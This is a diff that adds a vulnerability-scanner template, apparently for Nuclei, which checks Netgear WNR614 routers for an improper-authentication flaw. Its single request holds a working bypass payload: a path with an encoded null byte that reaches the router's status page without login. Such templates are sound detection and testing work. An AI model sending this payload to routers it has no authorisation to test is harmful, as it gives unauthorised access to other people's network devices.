@@ -1,0 +1,24 @@
+id: netgear-wnr614-auth-bypass
+info:
+  name: Netgear WNR614 - Improper Authentication
+  severity: high
+  tags:
+  - cve
+  - cve2024
+  - netgear
+  - router
+  - exposure
+  - wnr614
+  - unauth
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/RST_status.htm%00currentsetting.htm'
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - contains_all(body, "Router Information", "Show Statistics", "Internet Port")
+    - status_code == 200
+    condition: and
